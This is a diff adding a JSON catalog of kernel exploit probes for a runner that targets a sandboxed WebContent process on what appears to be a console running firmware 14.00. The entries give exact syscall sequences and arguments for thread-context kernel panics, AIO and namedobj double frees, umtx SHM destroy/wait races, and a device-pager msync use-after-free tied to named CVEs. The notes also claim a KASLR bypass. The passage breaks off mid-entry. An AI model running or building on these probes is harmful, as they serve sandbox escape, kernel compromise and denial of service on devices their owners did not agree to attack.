@@ -1,0 +1,6938 @@
+{
+ "_comment": "Exploit-directed probe catalog for probe_runner.py. Each entry runs in ONE pivot. 'rank' = static lead priority (higher = aimed deeper at kernel R/W); the runner then re-orders each round by observed PROGRESS (how far the call got), so the probe that reaches furthest leads the next rinse/repeat round. 'note' states the hypothesis and what a positive result buys us. '$last:group:index' args are filled from a prior returned run's oracle (dependent chains without a load gadget). 'depends' defers an entry until its producer group exists.",
+ "probes": [
+  {
+   "name": "P24_thr_create_zero_ctx",
+   "rank": 150,
+   "probe": "thr_create_zero_ctx",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "KERNEL PANIC (measured on 14.10; thr_create is reachable from WebContent per INDEX p819): thr_create(430) with a ZEROED ucontext panics the kernel (CS=0); CS=0x43/SS=0x3B instead returns -1 with no panic (CHANGELOG Phase 19, probes 58e/76c/76d/76e/80a; CONTRIBUTORS Cruby). Arg order (ctx,id,flags). Variant A = fully zeroed 0x800 ctx; variant B = gate fields only (magic +0x108=0x480, flags +0x0d0=0, type +0x110=0x10000) with CS/RIP/RSP left zero. Each attempt parks 4s in nanosleep so the child is scheduled. Panic => pivot never returns and the console stops pinging => runner classifies crash."
+  },
+  {
+   "name": "P24c_thr_create_cs43_control",
+   "rank": 149,
+   "probe": "thr_create_zero_ctx",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "variant": "c",
+    "park": 4
+   },
+   "note": "SAFE CONTROL for P24. Same gate fields (magic +0x108=0x480, flags +0x0d0=0, type +0x110=0x10000) plus CS=0x43/SS=0x3B (MC_CS +0x98, MC_SS +0xb0), RIP/RSP still zero. Corpus 80a (5 runs, 14.10): rv=-1 with real TIDs, NO panic. A visible rv=-1 here proves our chain really enters the kernel thr_create path with our context; the console must stay up. Run this BEFORE P24b so a P24b panic is attributable to CS=0 rather than to thr_create being unreachable."
+  },
+  {
+   "name": "P24b_thr_create_gated_cs0",
+   "rank": 148,
+   "probe": "thr_create_zero_ctx",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "variant": "b",
+    "park": 4
+   },
+   "note": "ISOLATION for P24. Only the three gate fields are set (magic +0x108=0x480, flags +0x0d0=0, type +0x110=0x10000); RIP/RSP/CS/SS all zero. If this panics while P24c (same context + CS=0x43/SS=0x3B) returned -1, the unchecked field is CS and the kernel consumed a caller-controlled ucontext without validating it. That is the R/W-adjacent finding (not just a DoS). If it returns -1 instead, the earlier console loss was not caused by CS=0 and P24 attribution must be revisited."
+  },
+  {
+   "name": "P24d_thr_create_valid_entry",
+   "rank": 147,
+   "probe": "thr_create_valid",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 4,
+    "child_sleep": 3600
+   },
+   "note": "DECISIVE after a+c both panicked. Fills BOTH thr_create pointers with an identical complete gated context (magic +0x108=0x480, flags +0x0d0=0, type +0x110=0x10000), so the result is invariant to the real argument order (ctx,id,flags) vs (id,ctx,flags). RIP=libkernel syscall stub, RSP=real stage stack pre-filled with [pop_rax,240,stub] and RAX=240, so a started child parks in a 1h nanosleep instead of faulting at 0. ret=0 + nonzero TID in either dumped buffer => a real thread started from WebContent and the earlier console losses were the RIP=0 child / ctx-shape, not a legalisation panic. ret=-1 => context was rejected, console should stay up. Panic => 14.00 mishandles even a fully valid gated context. PROBE_ENTER beacon now records which spec actually ran."
+  },
+  {
+   "name": "P31_thr_create_rflags",
+   "rank": 140,
+   "probe": "thr_create_valid",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 4,
+    "child_sleep": 3600,
+    "rflags": 514
+   },
+   "note": "RFLAGS hypothesis for the thr_create panic. All four earlier context shapes left MC_RFLAGS(+0xa0)=0; iretq to user mode with RFLAGS bit 1 clear raises #GP in kernel mode, which can panic. This is the fully valid gated context (RIP=libkernel syscall stub, RSP=stage stack, CS=0x43, SS=0x3b, RAX=nanosleep) plus RFLAGS=0x202. No panic => RFLAGS was the trigger and thr_create is usable; panic => the fault is elsewhere."
+  },
+  {
+   "name": "P48_thr_create_verified",
+   "rank": 160,
+   "probe": "thr_create_valid",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "verified": true,
+    "park": 4,
+    "child_sleep": 3600
+   },
+   "note": "The corpus's LIVE-VERIFIED 14.00 ucontext recipe (STATE.md 2026-11-29), which the earlier probes did not use: mcontext at +0x40 with standard FreeBSD offsets - rdi +0x48, rax +0x78, rip +0xe0, cs +0xe8, rflags +0xf0, rsp +0xf8, ss +0x100, mc_len +0x108=0x480, fpformat +0x110=0x10000, ownedfp +0x118=0x20000. The previous contexts wrote RIP/CS/RSP/SS at 0x90/0x98/0xa8/0xb0 (wrong fields) and left ownedfp unset, which explains all four panics. Expected: thr_create returns 0 and the child parks in nanosleep (no panic)."
+  },
+  {
+   "name": "P49_cpuset_pin",
+   "rank": 159,
+   "probe": "cpuset_probe",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Is cpuset_setaffinity(488) allowed on 14.00 from WebContent? The corpus's reproducible AIO double-free could not be reclaimed because parent and child frees land in different per-CPU UMA caches and 488 was EPERM on 14.10. set(CPU0) then get: set=0 and mask=1 => thread pinning works, which makes deterministic same-CPU reclaim possible."
+  },
+  {
+   "name": "P50_aio_doublefree",
+   "rank": 161,
+   "probe": "thr_new_aio_doublefree",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 0
+   },
+   "note": "Rebuild of the corpus's reproducible AIO double-free (STATE.md 2026-11-29). 669(count=2,class=3,ids=IDBUF) -> 200ms -> barrier-synced child 662(IDBUF,1) + parent 662(IDBUF,1) -> 8-submit spray. The ID buffer is the syscall argument, so the runtime ids flow without a load gadget. Positive = kernel panic or both deletes returning 0 with a corrupted zone; then reclaim is the next problem."
+  },
+  {
+   "name": "P50a_aio_submit",
+   "rank": 160,
+   "probe": "thr_new_aio_doublefree",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "submit"
+   },
+   "note": "Staged AIO isolation after P50 hung with no dump. Stage 'submit': mmap barrier page, aio_init, 669(count=2,class=3,ids=IDBUF). Dump shows the id buffer and every return, so if this stage returns we know exactly how far the AIO path is safe."
+  },
+  {
+   "name": "P50b_aio_one_delete",
+   "rank": 159,
+   "probe": "thr_new_aio_doublefree",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "one_delete"
+   },
+   "note": "Staged AIO isolation after P50 hung with no dump. Stage 'one_delete': mmap barrier page, aio_init, 669(count=2,class=3,ids=IDBUF), 200ms park, 662(IDBUF,1). Dump shows the id buffer and every return, so if this stage returns we know exactly how far the AIO path is safe."
+  },
+  {
+   "name": "P50c_aio_race_nospray",
+   "rank": 158,
+   "probe": "thr_new_aio_doublefree",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "race_nospray"
+   },
+   "note": "Race isolation after P50 hung: barrier-synced child 662(id0) and parent 662(id0) with NO reclaim spray. If this returns, the spray caused the hang; if it hangs, the concurrent double delete deadlocks."
+  },
+  {
+   "name": "P51_aio_serial2",
+   "rank": 157,
+   "probe": "thr_new_aio_doublefree",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "serial2"
+   },
+   "note": "Serialized AIO double delete: submit(2) -> child deletes id0 -> parent deletes id0 again -> parent deletes id1. If the second id0 delete frees the group while id1 still names it, the id1 delete is a UAF. Dump: idbuf, child_del, resc."
+  },
+  {
+   "name": "P25_thr_new_child",
+   "rank": 146,
+   "probe": "thr_new_child",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 4,
+    "shape": "failtest"
+   },
+   "note": "THREAD CREATION CONFIRMED on 14.00 from WebContent: thr_new(455) returned 0 and the kernel stored a nonzero child_tid (0x18ebf, then 0x18a5f). This version determines whether the child EXECUTES: two children are created in one pivot (raw vs page-aligned stack). Each child chain runs pipe(fds), then stores its return value over a 0xdeadbeef sentinel with store_rax, then spins safely. Interpretation: fds non-zero => pipe executed; mk=0 => child reached the store with a successful pipe; mk=errno => child ran but pipe failed; mk=0xdeadbeef => child never executed the chain. The same payload also emits KR_KBASE (kernel text base), so KASLR is defeated in the run."
+  },
+  {
+   "name": "P47_namedobj_race",
+   "rank": 147,
+   "probe": "thr_new_namedobj_race",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "id": 159,
+    "park": 1
+   },
+   "note": "Concurrent namedobj DELETE on the same id (159, deterministic in a fresh process). Child waits on a futex barrier, parent wakes it and deletes at the same moment. Both deletes can free the same 0x18 object + 0x20 name buffer => double free. Positive = kernel panic or heap corruption; the child's stored delete return is dumped either way."
+  },
+  {
+   "name": "P26_thr_new_wake",
+   "rank": 145,
+   "probe": "thr_new_wake",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 4
+   },
+   "note": "CONCURRENCY PROOF with a guaranteed dump. Parent: thr_new, then _umtx_op(454, WAIT=2) on a futex with a 4s timeout. Child: nanosleep(1s) then _umtx_op(454, WAKE=3, 1) on the same futex, then spins. Parent WAIT returns 0 => the child executed and woke the parent (real cross-thread concurrency). Returns 60 (ETIMEDOUT) => the child never ran. Any other value is logged verbatim. Because the wait has a timeout, the pivot must return and dump even if the child is dead."
+  },
+  {
+   "name": "P60_ipmi_connect_block",
+   "rank": 150,
+   "probe": "thr_new_ipmi_connect_block",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Decisive H4/H5 prerequisite: does IPMI connect(0x400) sleep in conn_wait with a real client and a timeout block? Parent creates a client and a thr_new child calls connect; after 2s the child connect return is dumped. 0xdeadbeef = still blocked (H5 live); -1 = returned immediately (H5 closed). BUFS: cid, conn_ret, cout, tid."
+  },
+  {
+   "name": "P46_shm_obj_abi",
+   "rank": 142,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "map",
+      "sys": 477,
+      "args": [
+       838860800,
+       65536,
+       3,
+       4097,
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "creat_obj",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "close0",
+      "sys": 6,
+      "args": [
+       0
+      ]
+     },
+     {
+      "group": "creat2",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "lookup_obj",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       2,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "destroy_obj",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       3,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "lookup_gone",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       2,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "wake_ctl",
+      "sys": 454,
+      "args": [
+       838860800,
+       3,
+       1,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Disambiguates the SHM ABI version. Every SHM op with the key in uaddr1 returned -1 (P45) while earlier runs that passed the key in obj returned 0. This uses obj as the key: CREAT, close(0), CREAT, LOOKUP, DESTROY, LOOKUP, plus a WAKE control. If close0 returns 0 then CREAT really returned fd 0; if close0 is -1 then the 0s were not fds. Positive fds here confirm the old (obj-key) ABI and let the destroy race be built on it."
+  },
+  {
+   "name": "P45_shm_census",
+   "rank": 143,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "map",
+      "sys": 477,
+      "args": [
+       838860800,
+       65536,
+       3,
+       4097,
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "creat_shared",
+      "sys": 454,
+      "args": [
+       0,
+       25,
+       1,
+       838860800,
+       0
+      ]
+     },
+     {
+      "group": "creat_1000",
+      "sys": 454,
+      "args": [
+       0,
+       25,
+       1,
+       4096,
+       0
+      ]
+     },
+     {
+      "group": "creat_zero",
+      "sys": 454,
+      "args": [
+       0,
+       25,
+       1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "lookup_zero",
+      "sys": 454,
+      "args": [
+       0,
+       25,
+       2,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "alive_shared",
+      "sys": 454,
+      "args": [
+       0,
+       25,
+       4,
+       838860800,
+       0
+      ]
+     },
+     {
+      "group": "alive_zero",
+      "sys": 454,
+      "args": [
+       0,
+       25,
+       4,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "wake",
+      "sys": 454,
+      "args": [
+       838860800,
+       3,
+       1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "badop",
+      "sys": 454,
+      "args": [
+       0,
+       999,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "SHM semantics census after contradictory results (CREAT on a shared page returned -1 while earlier calls returned 0). One pivot: mmap shared page; CREAT with key=shared, key=0x1000, key=0; LOOKUP key=0; ALIVE with shared and 0; WAKE on shared; and an invalid op (999) as a reachability control. Every return is dumped per group. Expected shape if the ABI is sane: badop=-1, wake=0, and the SHM keys reveal which addresses the registry accepts."
+  },
+  {
+   "name": "P27_umtx_shm_abi",
+   "rank": 144,
+   "probe": "umtx_shm_probe",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "mode": "cl"
+   },
+   "note": "Measures the _umtx_op(454) SHM ABI on 14.00 in one pivot: CREAT(key, size 0x1000), LOOKUP, DESTROY, LOOKUP. Dump shows PROBE_CALL i=0..3 with each return value. If the ABI guess is right: 0, 0, 0, -1. That is the prerequisite for the threaded SHM destroy/wait race (CVE-2024-43102 shape) now that thr_new children execute. RESULT 2026-12-12: all four calls returned -1 (CREAT, LOOKUP, DESTROY, LOOKUP) on a page-aligned private stage address, so the SHM key must not be private memory or the ABI differs."
+  },
+  {
+   "name": "P28_umtx_shm_shared",
+   "rank": 143,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "mapShared",
+      "sys": 477,
+      "args": [
+       838860800,
+       65536,
+       3,
+       4097,
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "creat_sz1000",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       1,
+       4096,
+       0
+      ]
+     },
+     {
+      "group": "lookup1",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       2,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "destroy1",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       3,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "lookup_gone",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       2,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "creat_sz0",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "lookup2",
+      "sys": 454,
+      "args": [
+       838860800,
+       25,
+       2,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "creat_stage",
+      "sys": 454,
+      "args": [
+       "@buf:key3:0x1000",
+       25,
+       1,
+       4096,
+       0
+      ]
+     },
+     {
+      "group": "lookup_stage",
+      "sys": 454,
+      "args": [
+       "@ref:key3",
+       25,
+       2,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "destroy_stage",
+      "sys": 454,
+      "args": [
+       "@ref:key3",
+       25,
+       3,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "UMTX SHM with the canonical address type: a MAP_SHARED|MAP_ANON page at a fixed hint (0x32000000) instead of private stage memory. Sequence: mmap shared -> CREAT (size 0x1000) -> LOOKUP -> DESTROY -> LOOKUP (expect gone) -> CREAT with size 0 -> LOOKUP -> CREAT on stage memory -> LOOKUP -> DESTROY. Returns are dumped per group. If shared-page CREAT returns 0 while stage CREAT returns -1, SHM is usable and the threaded destroy/wait race becomes the next build. If everything is -1, the sandbox or the ABI is closed and the SHM lead is dead on 14.00."
+  },
+  {
+   "name": "P29_shm_race_v0",
+   "rank": 142,
+   "probe": "thr_new_shm_race",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 2,
+    "rounds": 16
+   },
+   "note": "First threaded kernel race: MAP_SHARED page at 0x32000000, SHM CREAT, thr_new child looping _umtx_op(SHM LOOKUP=2) forever, parent parks 2s then DESTROY=3 x8 then parks 1s. Positive signal = console panic or renderer hang. Clean return = window missed or object refcounted. The child loop uses only syscalls that returned 0 in P28."
+  },
+  {
+   "name": "P30_shm_wait_race",
+   "rank": 141,
+   "probe": "thr_new_shm_race",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 1,
+    "shape": "wait"
+   },
+   "note": "SHM destroy UNDER A BLOCKED WAITER - the real CVE-2024-43102 shape. Shared page 0x32000000, CREAT, thr_new child does _umtx_op(SHM WAIT=2) with a 5s timeout (it blocks while holding a reference to the SHM object), parent parks 1s, DESTROYs the SHM, then WAKEs the futex. Panic or hang = the destroy freed an object the waiter still uses (positive). Clean return = refcounted correctly or window missed."
+  },
+  {
+   "name": "P33_vm_msync_race",
+   "rank": 139,
+   "probe": "thr_new_vm_race",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 1
+   },
+   "note": "msync vs remap race (device-pager UAF shape, CVE-2026-49418 family). Shared anon mapping at 0x33000000; thr_new child loops msync(MS_INVALIDATE); parent does 8x MAP_FIXED remap then 4x munmap+remap. Child survives msync errors (TLS proven), so console DOWN = kernel UAF panic, hang = wedged race, clean = window missed."
+  },
+  {
+   "name": "P34_dmem_map_msync",
+   "rank": 185,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "open_p0",
+      "sys": 5,
+      "args": [
+       "@str:p0:32:/dev/dmem0",
+       2,
+       0
+      ]
+     },
+     {
+      "group": "map_hint",
+      "sys": 477,
+      "args": [
+       12884901888,
+       65536,
+       3,
+       1,
+       5,
+       0
+      ]
+     },
+     {
+      "group": "ms_inv",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "ms_sync",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "map_fix",
+      "sys": 477,
+      "args": [
+       12884901888,
+       65536,
+       3,
+       17,
+       5,
+       0
+      ]
+     },
+     {
+      "group": "ms_inv2",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "unmap",
+      "sys": 73,
+      "args": [
+       12884901888,
+       65536
+      ]
+     }
+    ]
+   },
+   "note": "Proper retry of the device-pager msync lead with the REAL fd. P23 opened /dev/dmem0 as fd 5 (fresh process) but then mmap'd fds 5..10 with MAP_FIXED; every map returned -1, so msync never had a device mapping. Here: open dmem0 (fd 5), mmap at the 0x300000000 hint WITHOUT MAP_FIXED, msync INVALIDATE and SYNC|INVALIDATE, then MAP_FIXED retry, msync, unmap. If map_hint returns 0x300000000 the device pager is mapped and the msync returns tell us whether CVE-2026-49418's invalidate path is reachable."
+  },
+  {
+   "name": "P23_msync_dmem_devpager",
+   "rank": 130,
+   "probe": "batch",
+   "retries": 10,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "CVE-2026-49418 DEVICE-PAGER variant. Corpus probes 58f/161a/67a used /dev/dmem0 msync(65) MS_INVALIDATE, not anon. Open /dev/dmem0-2,/dev/gc,/dev/dce,/dev/zero (expected fds 5..10), mmap each MAP_SHARED|MAP_FIXED, then msync INVALIDATE and SYNC|INVALIDATE, copyin the pages, unmap. Anon 477 mapping + every msync flag combo is the control. Any hang, ping loss, or stale read = positive. All opens/maps -1 = WebContent cannot reach the device pager.",
+   "spec": {
+    "calls": [
+     {
+      "group": "open_p0",
+      "sys": 5,
+      "args": [
+       "@str:p0:32:/dev/dmem0",
+       2,
+       0
+      ]
+     },
+     {
+      "group": "open_p1",
+      "sys": 5,
+      "args": [
+       "@str:p1:32:/dev/dmem1",
+       2,
+       0
+      ]
+     },
+     {
+      "group": "open_p2",
+      "sys": 5,
+      "args": [
+       "@str:p2:32:/dev/dmem2",
+       2,
+       0
+      ]
+     },
+     {
+      "group": "open_p3",
+      "sys": 5,
+      "args": [
+       "@str:p3:32:/dev/gc",
+       2,
+       0
+      ]
+     },
+     {
+      "group": "open_p4",
+      "sys": 5,
+      "args": [
+       "@str:p4:32:/dev/dce",
+       2,
+       0
+      ]
+     },
+     {
+      "group": "open_p5",
+      "sys": 5,
+      "args": [
+       "@str:p5:32:/dev/zero",
+       2,
+       0
+      ]
+     },
+     {
+      "group": "map0",
+      "sys": 477,
+      "args": [
+       12884901888,
+       65536,
+       3,
+       17,
+       5,
+       0
+      ]
+     },
+     {
+      "group": "map1",
+      "sys": 477,
+      "args": [
+       13153337344,
+       65536,
+       3,
+       17,
+       6,
+       0
+      ]
+     },
+     {
+      "group": "map2",
+      "sys": 477,
+      "args": [
+       13421772800,
+       65536,
+       3,
+       17,
+       7,
+       0
+      ]
+     },
+     {
+      "group": "map3",
+      "sys": 477,
+      "args": [
+       13690208256,
+       65536,
+       3,
+       17,
+       8,
+       0
+      ]
+     },
+     {
+      "group": "map4",
+      "sys": 477,
+      "args": [
+       13958643712,
+       65536,
+       3,
+       17,
+       9,
+       0
+      ]
+     },
+     {
+      "group": "map5",
+      "sys": 477,
+      "args": [
+       14227079168,
+       65536,
+       3,
+       17,
+       10,
+       0
+      ]
+     },
+     {
+      "group": "ms_inv0",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "ms_inv1",
+      "sys": 65,
+      "args": [
+       13153337344,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "ms_inv2",
+      "sys": 65,
+      "args": [
+       13421772800,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "ms_inv3",
+      "sys": 65,
+      "args": [
+       13690208256,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "ms_inv4",
+      "sys": 65,
+      "args": [
+       13958643712,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "ms_inv5",
+      "sys": 65,
+      "args": [
+       14227079168,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "ms_syncinv0",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "ms_syncinv1",
+      "sys": 65,
+      "args": [
+       13153337344,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "ms_syncinv2",
+      "sys": 65,
+      "args": [
+       13421772800,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "ms_syncinv3",
+      "sys": 65,
+      "args": [
+       13690208256,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "ms_syncinv4",
+      "sys": 65,
+      "args": [
+       13958643712,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "ms_syncinv5",
+      "sys": 65,
+      "args": [
+       14227079168,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "wr0",
+      "sys": 4,
+      "args": [
+       1,
+       12884901888,
+       256
+      ]
+     },
+     {
+      "group": "wr1",
+      "sys": 4,
+      "args": [
+       1,
+       13153337344,
+       256
+      ]
+     },
+     {
+      "group": "wr2",
+      "sys": 4,
+      "args": [
+       1,
+       13421772800,
+       256
+      ]
+     },
+     {
+      "group": "wr3",
+      "sys": 4,
+      "args": [
+       1,
+       13690208256,
+       256
+      ]
+     },
+     {
+      "group": "wr4",
+      "sys": 4,
+      "args": [
+       1,
+       13958643712,
+       256
+      ]
+     },
+     {
+      "group": "wr5",
+      "sys": 4,
+      "args": [
+       1,
+       14227079168,
+       256
+      ]
+     },
+     {
+      "group": "mapA",
+      "sys": 477,
+      "args": [
+       15569256448,
+       65536,
+       3,
+       4114,
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "msA_f0",
+      "sys": 65,
+      "args": [
+       15569256448,
+       65536,
+       0
+      ]
+     },
+     {
+      "group": "msA_f1",
+      "sys": 65,
+      "args": [
+       15569256448,
+       65536,
+       1
+      ]
+     },
+     {
+      "group": "msA_f2",
+      "sys": 65,
+      "args": [
+       15569256448,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "msA_f4",
+      "sys": 65,
+      "args": [
+       15569256448,
+       65536,
+       4
+      ]
+     },
+     {
+      "group": "msA_f6",
+      "sys": 65,
+      "args": [
+       15569256448,
+       65536,
+       6
+      ]
+     },
+     {
+      "group": "msA_f3",
+      "sys": 65,
+      "args": [
+       15569256448,
+       65536,
+       3
+      ]
+     },
+     {
+      "group": "unmap0",
+      "sys": 73,
+      "args": [
+       12884901888,
+       65536
+      ]
+     },
+     {
+      "group": "unmap1",
+      "sys": 73,
+      "args": [
+       13153337344,
+       65536
+      ]
+     },
+     {
+      "group": "unmap2",
+      "sys": 73,
+      "args": [
+       13421772800,
+       65536
+      ]
+     },
+     {
+      "group": "unmap3",
+      "sys": 73,
+      "args": [
+       13690208256,
+       65536
+      ]
+     },
+     {
+      "group": "unmap4",
+      "sys": 73,
+      "args": [
+       13958643712,
+       65536
+      ]
+     },
+     {
+      "group": "unmap5",
+      "sys": 73,
+      "args": [
+       14227079168,
+       65536
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P22_msync_devpager_uaf",
+   "rank": 120,
+   "probe": "batch",
+   "retries": 10,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "TOP GOLD (CVE-2026-49418): msync(65) MS_INVALIDATE on a GPU-mmap(477) page. Corpus: GPU mmap 477 is PERMITTED from WebContent and mmap(0x300000000,..,7,0x1012) lands fixed (p828-p830 [M]). The device pager free/invalidate path is the documented UAF: invalidate the pages, MAP_FIXED over the same range, then copyin/write from the stale page, unmap and repeat. Panic or stale-page leak = positive; msync returning clean 0 with no effect = negative.",
+   "spec": {
+    "calls": [
+     {
+      "group": "sock",
+      "sys": 97,
+      "args": [
+       2,
+       2,
+       0
+      ]
+     },
+     {
+      "group": "map",
+      "sys": 477,
+      "args": [
+       12884901888,
+       65536,
+       7,
+       4114,
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "msINV",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "mapFIX",
+      "sys": 477,
+      "args": [
+       12884901888,
+       65536,
+       7,
+       4114,
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "wrUAF",
+      "sys": 4,
+      "args": [
